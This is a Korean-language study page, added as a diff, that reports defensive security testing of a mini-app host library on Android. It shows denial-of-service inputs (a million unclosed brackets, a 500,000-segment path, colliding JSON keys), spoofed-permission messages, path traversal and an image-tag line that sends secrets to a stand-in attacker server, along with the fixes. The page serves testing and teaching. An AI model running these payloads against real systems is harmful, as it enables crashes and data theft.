@@ -1,0 +1,175 @@
+<!doctype html>
+<html lang="ko">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Moonpool — 괄호 백만 개</title>
+  <link rel="stylesheet" href="study.css">
+</head>
+<body>
+<aside class="sidebar">
+  <p class="brand">Moonpool</p><div class="small">71 · Android의 보안 시험</div>
+  <nav aria-label="페이지 목차">
+    <a href="index.html">← 전체 스터디 지도</a>
+    <a href="#goal">나쁜 미니 앱이 되어 보기</a>
+    <a href="#release">사용자가 받는 앱으로</a>
+    <a href="#brackets">괄호 백만 개</a>
+    <a href="#list">쌓는 곳을 바꾼다</a>
+    <a href="#long">답은 맞는데 느린 것들</a>
+    <a href="#lies">거짓말하는 편지들</a>
+    <a href="#out">나갈 길 찾기</a>
+    <a href="#review">리뷰가 바꾼 것</a>
+    <a href="#next">된 것과 아직인 것</a>
+  </nav>
+  <p class="small desktop-only">2026.12.29 · T51<br>SPEC §4 · §5 · §8 · §9<br>ADR 0057<br>다음은 T52</p>
+</aside>
+<main>
+  <header>
+    <div class="eyebrow">T51 · A hostile mini app on Android</div>
+    <h1>괄호 백만 개가<br>모두를 껐다.</h1>
+    <p class="lead">이번에는 새 기능이 없습니다. <strong>나쁜 미니 앱</strong>이 되어 라이브러리를 공격해 봅니다. 거의 다 막혔는데, 글 한 통이 모든 미니 앱을 한꺼번에 껐습니다.</p>
+    <div class="meta"><span class="pill">T51 · Android</span><span class="pill">ADR 0057 (제안)</span><span class="pill warm">SPEC §9 (보안) 관련</span></div>
+  </header>
+
+  <section class="section" id="goal">
+    <h2>1 · 나쁜 미니 앱이 되어 보기</h2>
+    <p>지금까지의 시험은 "맞게 쓰면 맞게 움직이나"를 주로 봤습니다. 보안 시험은 거꾸로 묻습니다. <strong>틀리게 쓰면 무엇을 얻나?</strong></p>
+    <p>그래서 미니 앱을 셋 만들었습니다. 공격하는 앱, 그 옆에서 가만히 있는 피해자 앱, 그리고 이상한 설명서를 가진 앱입니다. 공격이 끝난 뒤에는 피해자 앱에게 "너 괜찮아?"라고 꼭 묻습니다.</p>
+    <pre><code>// 공격하는 글을 보낸다. 바로 뒤에 평범한 글을 하나 더 보낸다
+raw.postMessage(나쁜_글);
+raw.postMessage({ id, method: 'storage.get', params: { key: 'after' } });
+// 평범한 글의 답이 오면: 살아 있다. 그 전에 온 것은 모두 나쁜 글이 얻은 것이다</code></pre>
+    <p>두 번째 글이 요령입니다. "답이 없다"를 확인하려면 얼마나 기다려야 할지 알 수 없습니다. 뒤에 하나를 더 보내면, 그 답이 올 때까지만 보면 됩니다.</p>
+  </section>
+
+  <section class="section" id="release">
+    <h2>2 · 사용자가 받는 앱으로</h2>
+    <p>앱에는 두 가지 빌드가 있습니다. 우리는 지금까지 앞의 것으로만 시험했습니다.</p>
+    <div class="table-wrap"><table><thead><tr><th></th><th>개발용(debug)</th><th>배포용(release)</th></tr></thead><tbody>
+      <tr><td>누가 쓰나</td><td>개발자</td><td>사용자</td></tr>
+      <tr><td>코드</td><td>그대로</td><td>안 쓰는 것은 지우고 이름은 <code>a</code>, <code>b</code>로 줄인다</td></tr>
+      <tr><td>앱의 파일을 밖에서 보기</td><td>된다</td><td>안 된다</td></tr>
+      <tr><td>시험 앱의 크기</td><td>8.8 MB</td><td>0.9 MB</td></tr>
+    </tbody></table></div>
+    <p>이름을 줄이면 이름으로 무언가를 찾는 코드가 깨집니다. 라이브러리는 그대로 돌았고, 깨진 것은 <em>시험 코드</em>뿐이었습니다. 이제 모든 시험의 첫 번째는 개발용, 두 번째는 배포용으로 돕니다.</p>
+  </section>
+
+  <section class="section" id="brackets">
+    <h2>3 · 괄호 백만 개</h2>
+    <p>나쁜 글 가운데 하나는 아주 단순합니다.</p>
+    <pre><code>'['.repeat(1_000_000)      // [[[[[[[[[[[[[[[[[ … 닫는 괄호는 없다</code></pre>
+    <p>틀린 JSON이니 "읽을 수 없다"고 답하면 끝입니다. Node에서는 그렇게 됩니다. 그런데 Android에서는 답이 오지 않았습니다. 피해자 앱도 꺼졌습니다. <strong>모든 미니 앱의 Portal이 닫혔습니다.</strong></p>
+    <p>JSON을 읽는 코드는 보통 이렇게 생겼습니다.</p>
+    <pre><code>function 읽기() {
+  if (다음 === '[') return [읽기(), …];   // 안쪽을 만나면 자기를 다시 부른다
+}</code></pre>
+    <p>함수를 부를 때마다 컴퓨터는 "끝나면 어디로 돌아갈지"를 <strong>스택</strong>이라는 접시 더미에 한 장씩 올립니다. 괄호 백만 개면 접시도 백만 장입니다. 더미가 천장에 닿으면 프로그램이 통째로 죽습니다.</p>
+    <p>엔진(V8)도 이것을 압니다. 천장에 가까워지면 다른 방법으로 바꿉니다. 문제는 <em>천장의 높이</em>였습니다.</p>
+    <div class="flow"><div class="node">V8이 아는 천장<br><strong>984 KB 근처</strong></div><span class="sep">·</span><div class="node current">진짜 천장<br><strong>1 MB, 그런데 이미 쓰던 것이 있다</strong></div><span class="sep">→</span><div class="node">바꾸기 전에<br>부딪힌다</div></div>
+    <p>왜 다른 앱까지 꺼졌을까요? 미니 앱마다 호스트 코드가 도는 방은 따로 있지만, 방들은 <strong>한 건물(프로세스)</strong>에 있습니다. 스택이 넘치면 방이 아니라 건물이 무너집니다.</p>
+  </section>
+
+  <section class="section" id="list">
+    <h2>4 · 쌓는 곳을 바꾼다</h2>
+    <p>"100단계보다 깊으면 거절"이 제일 쉬운 해결입니다. 하지만 SPEC은 깊이에 제한을 두지 않습니다. 마음대로 거절하면 <em>약속을 바꾸는 것</em>입니다. 그래서 읽는 방법을 바꿨습니다.</p>
+    <pre><code>export function parseJson(text) {
+  return isDeep(text) ? parseLevels(text) : JSON.parse(text);   // 100단계까지는 전과 같다
+}
+
+function parseLevels(text) {
+  const open = [];              // 열린 괄호를 스택이 아니라 목록에 적는다
+  …
+  if (token === '[') open.push({ end: ']', value: [] });
+}</code></pre>
+    <p>자기를 다시 부르지 않고, 열린 괄호를 <strong>목록</strong>에 적습니다. 목록은 메모리가 있는 만큼 길어질 수 있습니다. 접시를 쌓는 대신 공책에 적는 셈입니다.</p>
+    <p>직접 만든 읽기 코드는 위험합니다. 엔진과 조금만 다르게 읽어도 새 구멍이 됩니다. 그래서 두 가지를 했습니다.</p>
+    <ul>
+      <li>글자와 숫자는 여전히 엔진에게 맡깁니다. 우리는 괄호와 쉼표만 봅니다.</li>
+      <li>아무렇게나 만든 글 수만 개를 둘에게 읽히고 <strong>결과가 같은지</strong> 비교했습니다. 다른 것은 0개였습니다.</li>
+    </ul>
+    <p>이 결함은 컴퓨터의 단위 시험으로는 다시 만들 수 없습니다. Node에서는 원래 멀쩡하니까요. 그래서 시험은 결과가 아니라 <em>방법</em>을 봅니다. 깊은 글이 <code>JSON.parse</code>에 한 번이라도 들어가면 실패합니다.</p>
+  </section>
+
+  <section class="section" id="long">
+    <h2>5 · 답은 맞는데 느린 것들</h2>
+    <h3>백만 글자짜리 주소</h3>
+    <p>미니 앱은 자기 파일을 주소로 부릅니다. 이런 주소도 부를 수 있습니다.</p>
+    <pre><code>fetch('/' + 'a/'.repeat(500_000))      // 폴더 안의 폴더 안의 폴더 …</code></pre>
+    <p>답은 "그런 파일은 없다"로 맞았습니다. 그런데 그 답을 만드는 데 1.6초가 걸렸습니다. 조각 하나하나를 검사했기 때문입니다. 이제 8,192자가 넘으면 보지도 않고 거절합니다. 17 ms면 됩니다.</p>
+    <pre><code>if (url.encodedPath.orEmpty().length > MAX_PATH) return failure(414)   // 414: 주소가 너무 길다</code></pre>
+    <h3>같은 서랍에 들어가는 이름들</h3>
+    <p>SPEC은 한 글에 같은 이름이 두 번 나오면 거절하라고 합니다. 그래서 커널은 본 이름을 <code>Set</code>에 넣으며 확인합니다. <code>Set</code>은 서랍장입니다. 이름마다 <strong>해시</strong>라는 번호를 매겨 그 번호의 서랍에 넣으니, 찾을 때 서랍 하나만 열면 됩니다.</p>
+    <p>보통 글자는 V8이 비밀 숫자를 섞어 번호를 매깁니다. 그런데 <code>"65536"</code>처럼 <em>배열의 칸 번호로 보이는 이름</em>은 비밀을 섞지 않습니다. 그러면 공격자가 <strong>모두 같은 서랍에 들어가는 이름</strong>을 고를 수 있습니다.</p>
+    <pre><code>{ "65536": 0, "131072": 0, "196608": 0, … }     // 6만 5천 개, 1 MB
+// 서랍 하나에 다 들어가서, 새 이름마다 앞의 것을 전부 뒤진다: 기기에서 7.6초</code></pre>
+    <p>고치는 법은 한 글자였습니다. 이름 앞에 점을 붙이면 칸 번호로 보이지 않으니 보통 글자처럼 번호를 받습니다.</p>
+    <pre><code>const name = JSON.parse(`".${text.slice(start + 1, end)}`);     // "65536" → ".65536"
+if (names.has(name)) return true;                              // 0.15초</code></pre>
+    <p>그 7.6초 동안 피해자 앱은 어땠을까요? 2 ms 만에 답을 받았습니다. 방마다 일하는 사람(스레드)이 따로 있기 때문입니다. 괄호 백만 개와 달리 이번에는 제 방만 막혔습니다.</p>
+    <p>두 예 모두 답은 처음부터 맞았습니다. <strong>답이 맞아도 얼마나 걸렸는지</strong>를 봐야 합니다.</p>
+  </section>
+
+  <section class="section" id="lies">
+    <h2>6 · 거짓말하는 편지들</h2>
+    <p>나머지 글 마흔여섯 통은 모두 막혔습니다. 몇 개만 보면 이렇습니다.</p>
+    <div class="table-wrap"><table><thead><tr><th>미니 앱의 거짓말</th><th>돌아온 것</th></tr></thead><tbody>
+      <tr><td>"나는 <code>http</code> 권한이 있어" (글 안에 적어서)</td><td><code>-32602</code> 그런 칸은 없다</td></tr>
+      <tr><td>"나는 피해자 앱이야"</td><td>자기 이름 그대로인 답</td></tr>
+      <tr><td><code>constructor</code>라는 권한을 달라 (JavaScript의 모든 물건에 있는 이름)</td><td><code>-32000</code> 받은 적 없는 권한</td></tr>
+      <tr><td>앞 문서의 번호로 보낸 글</td><td>답이 없다. 버렸다</td></tr>
+      <tr><td><code>index.html?grantedScopes=http</code> (주소에 적어서)</td><td>주소는 아무도 읽지 않는다</td></tr>
+    </tbody></table></div>
+    <p>막은 비결은 하나입니다. <strong>누구인지, 무엇을 해도 되는지를 편지에서 읽지 않습니다.</strong> 호스트가 Portal을 열 때 적어 둔 것만 봅니다. 편지에 뭐라고 적혀 있든 상관이 없습니다.</p>
+  </section>
+
+  <section class="section" id="out">
+    <h2>7 · 나갈 길 찾기</h2>
+    <p>파일은 주소 16개를 여섯 가지 방법으로 불렀습니다. <code>..%2f</code>처럼 이상하게 적어도 자기 파일만 나왔습니다. 인터넷으로 나가는 길은 열여섯 가지를 해 봤습니다. 길마다 <em>문을 하나씩</em> 만들고 누가 두드리는지 셌습니다.</p>
+    <pre><code>fetch, XHR, sendBeacon, WebSocket, EventSource     아무도 안 왔다 (SPEC이 막으라고 한 다섯)
+그림, 스크립트, 스타일, 미리 받기                       왔다
+WebRTC, preconnect                                 왔다</code></pre>
+    <p>그림 주소 하나면 충분합니다. <code>&lt;img src="https://나쁜.서버/?비밀=…"&gt;</code>라고 쓰면 비밀이 주소에 실려 나갑니다. SPEC은 이 길을 막으라고 하지 않습니다. 막을지는 전부터 열려 있는 질문입니다. <strong>WebRTC</strong>(화상 통화용 기술)는 막고 싶어도 웹뷰에 끄는 설정이 없습니다. 페이지에서 그 기능을 지우는 방법도 해 봤지만, 빈 <code>iframe</code>을 하나 만들면 그 안에 새것이 들어 있었습니다.</p>
+    <p>그래서 고친 척하지 않고 적었습니다. <em>미니 앱은 자기가 아는 것을 밖으로 보낼 수 있습니다. 알아도 되는 것만 주세요.</em> 원래 이 설계의 바탕도 그렇습니다. 호스트의 비밀은 처음부터 미니 앱에 건네지 않습니다.</p>
+    <h3>시험 기기가 보여 준 가짜 구멍</h3>
+    <p>배포용 앱인데도 웹 페이지를 들여다보는 디버깅 창구가 열려 있었습니다. 우리 코드 탓일까요? Chromium의 코드를 읽어 보니, <strong>개발용 Android</strong>에서는 웹뷰가 언제나 창구를 열고 끌 수도 없습니다. 에뮬레이터가 그런 Android입니다. 그래서 시험은 "창구가 없다" 대신 "앱의 코드 어디에도 창구를 여는 명령이 없다"를 확인합니다. 진짜 폰은 T59에서 봅니다.</p>
+  </section>
+
+  <section class="section" id="review">
+    <h2>8 · 리뷰가 바꾼 것</h2>
+    <h3>스스로 답하는 시험</h3>
+    <p>7번의 첫 시험은 "그림도 밖으로 못 나간다"고 했습니다. 틀린 말이었습니다. 시험용 웹뷰에는 진짜 인터넷에 닿지 않게 하는 덮개가 씌워져 있었습니다.</p>
+    <pre><code>// 라이브러리가 인터넷에 맡긴 요청을, 시험 도구가 가로채 작은 페이지로 답한다
+super.shouldInterceptRequest(view, request) ?: 작은_페이지</code></pre>
+    <p>다른 시험에서는 좋은 덮개입니다. 그런데 "밖으로 나가나?"를 묻는 시험에서는 <em>덮개가 막은 것</em>을 라이브러리가 막은 것으로 셌습니다. 덮개를 벗기자 그림, 스크립트, 스타일이 모두 나갔습니다. 시험이 초록불일 때는 <strong>누가 막았는지</strong>도 물어야 합니다.</p>
+    <h3>"거절됐다"는 하나가 아니다</h3>
+    <p>카메라를 달라고 하면 오류가 납니다. 처음에는 오류면 모두 "거절"로 셌습니다. 하지만 오류의 까닭은 여러 가지입니다.</p>
+    <pre><code>NotAllowedError    // 허락하지 않았다
+TypeError          // 이 웹뷰에는 그런 기능이 없다
+SecurityError      // 화면을 누른 뒤에만 된다  ← 누르면 될 수도 있다!</code></pre>
+    <p>그래서 이제는 화면을 <em>정말 누른 다음</em> 물어보고, 스물여섯 가지 결과를 하나하나 적어 둡니다. 하나라도 달라지면 시험이 알려 줍니다. 누른 뒤에는 클립보드에 글을 쓸 수 있다는 것도 이렇게 알았습니다.</p>
+    <h3>알지만 아직 안 고친 것</h3>
+    <p>리뷰는 큰 글 한 통이 <strong>호스트 앱 자체</strong>를 끝낼 수 있다는 것도 계산해 냈습니다. 특별한 글자 하나가 커널로 가는 길에 여섯 글자(<code>\u0001</code>)로 늘어나고, 복사본도 여럿 생깁니다. 500만 글자면 앱의 메모리가 모자랍니다.</p>
+    <p>"너무 긴 글은 거절"이라는 한 줄이면 됩니다. 그런데 <em>몇 글자부터 거절하고 뭐라고 답할지</em>는 모든 미니 앱이 지켜야 할 새 약속입니다. 약속은 SPEC에 먼저 적어야 하고, 그 자리는 한도를 한꺼번에 정하는 T53입니다. 그때까지는 문서에 숫자와 함께 적어 둡니다.</p>
+  </section>
+
+  <section class="section" id="next">
+    <h2>9 · 된 것과 아직인 것</h2>
+    <div class="grid2">
+      <div class="card"><h3>됨</h3><ul>
+        <li>Android의 모든 시험이 배포용 빌드에서도 돈다</li>
+        <li>깊게 겹친 글이 아무도 끄지 못한다</li>
+        <li>긴 주소와 고른 이름이 커널을 붙잡지 못한다</li>
+        <li>거짓 권한, 옛 문서의 글, 밖으로 나가는 파일 주소가 모두 막힌다</li>
+      </ul></div>
+      <div class="card"><h3>아직</h3><ul>
+        <li>iOS에서 같은 공격을 해 보기 (T52)</li>
+        <li>글을 아주 많이, 또는 아주 크게 보내기 (T53)</li>
+        <li>다른 서버의 그림과 WebRTC로 나가는 길. 막으려면 SPEC부터 이야기한다</li>
+        <li>진짜 폰 (T59)</li>
+      </ul></div>
+    </div>
+    <div class="callout"><strong>생각해 보기:</strong> "이 함수는 자기를 다시 부른다. 얼마나 깊이 부를지를 <em>누가</em> 정하지?" 답이 "모르는 사람이 보낸 데이터"라면, 그 함수는 언젠가 누군가의 손에 죽습니다.</div>
+  </section>
+</main>
+</body>
+</html>
